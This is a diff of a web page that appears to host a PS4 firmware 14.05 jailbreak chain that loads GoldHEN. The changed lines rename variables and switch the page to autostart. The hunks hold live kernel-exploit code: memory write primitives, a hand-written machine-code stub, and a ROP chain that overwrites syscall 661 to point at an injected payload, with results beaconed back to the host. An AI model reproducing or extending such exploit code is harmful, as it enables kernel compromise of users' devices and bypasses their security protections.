@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <!-- This site is hosted on B33. Anyone can build and deploy a site
-     like this one for free: https://netlify.new/?utm_campaign=loops&utm_source=ai-legible&utm_medium=owned&utm_content=comment&utm_id=e42cd0f5-f6ce-406e-9be3-0ed82e94de03
+     B33 local exploit package.
      B33 hosting facts for this site: static/SSR served via B33 Edge. -->
 <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
 <meta http-equiv="Pragma" content="no-cache">
@@ -1494,7 +1494,7 @@ function run(){
                                               var lowOff=Number(LOWP-RW.base);
                                               var tstub=[0x48,0xb8,0x78,0x56,0x34,0x12,0x00,0x00,0x00,0x00,0x48,0xb9,0x90,0x6c,0x00,0x00,0x00,0x00,0x00,0x00,0x48,0x89,0x01,0x31,0xc0,0xc3];
                                               for(var ts=0; ts<tstub.length; ts++) RW.view.setUint8(lowOff+ts,tstub[ts]);
-                                              var GHX=PAY+0x100200n;
+                                              var GOLDHEN=PAY+0x100200n;
                                               RW.view.setUint8(pOff+0x100200,0xff);
                                               RW.view.setUint8(pOff+0x100201,0x26);
                                               var S661=base+0x1102B70n+661n*0x30n;
@@ -1506,14 +1506,14 @@ function run(){
                                                 var gPopRaxK=base+0x28e8e5n, gStoreRax=base+0x18ce3bn;
                                                 var KARM=[
                                                   gPopRdiK, S661, 0n, gPopRaxK, new0, gStoreRax, 0n,
-                                                  gPopRdiK, S661+8n, 0n, gPopRaxK, GHX, gStoreRax, 0n,
+                                                  gPopRdiK, S661+8n, 0n, gPopRaxK, GOLDHEN, gStoreRax, 0n,
                                                   gPopRdiK, S661+0x28n, 0n, gPopRaxK, new28, gStoreRax, 0n,
                                                   gDoretiK
                                                 ];
                                                 var mArm=buildFire(KARM,"KARM");
                                                 var aN=qReadDword(S661), aC0=qReadDword(S661+8n), aC1=qReadDword(S661+0xcn), aT=qReadDword(S661+0x2cn);
                                                 var callv=(aC0!==null && aC1!==null)?((BigInt(aC1)<<32n)|BigInt(aC0)):0n;
-                                                var armOk=(aN===2n && aT===1n && callv===GHX);
+                                                var armOk=(aN===2n && aT===1n && callv===GOLDHEN);
                                                 ;
                                                 var TBODY=PAY+0x100400n;
                                                   RW.setWindow(PAY);
@@ -1787,7 +1787,7 @@ setTimeout(__go,1200);
   var sentDone = false;
   function sendTail(reason) {
     try {
-      var txt = "GHX14 " + reason + " attempt=" + (window.__ghAttempt || 1) + "\n" + lines.join("\n") + "\n";
+      var txt = "GOLDHEN14 " + reason + " attempt=" + (window.__ghAttempt || 1) + "\n" + lines.join("\n") + "\n";
       if (navigator.sendBeacon) navigator.sendBeacon("/result", txt);
     } catch (e) {}
   }
@@ -1798,7 +1798,7 @@ setTimeout(__go,1200);
       if (barEl) barEl.className = "ok";
       if (fillEl) fillEl.style.width = "100%";
       if (goldBtn) goldBtn.textContent = "GOLDHEN // LOADED";
-      addLine("GHX  GoldHEN launched", "ok");
+      addLine("GOLDHEN  GoldHEN launched", "ok");
       return;
     }
     if (/ERR|FAIL|ABORT|MISS|NOMATCH|THREW|MISMATCH/i.test(tag + " " + s)) {
@@ -1836,14 +1836,14 @@ setTimeout(__go,1200);
 
   var m = /PlayStation/.test(navigator.userAgent || "");
   setSt("READY", "");
-  addLine("GHX  B33 GOLDHEN  //  PS4 14.05  //  GoldHEN v2.419.3", "dim");
-  addLine("GHX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__ghAttempt, "dim");
-  addLine("GHX  press ROOT to run userland + kernel + GoldHEN", "dim");
+  addLine("GOLDHEN  B33 GOLDHEN  //  PS4 14.05  //  GoldHEN v2.4b19.3", "dim");
+  addLine("GOLDHEN  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__ghAttempt, "dim");
+  addLine("GOLDHEN  autostart - wait, do not close or reload", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
       setSt("RUN", "run");
-      addLine("GHX  ROOT pressed - wait, do not close or reload", "warn");
+      addLine("GOLDHEN  autostart - wait, do not close or reload", "warn");
     });
   }
   window.addEventListener("error", function (e) {
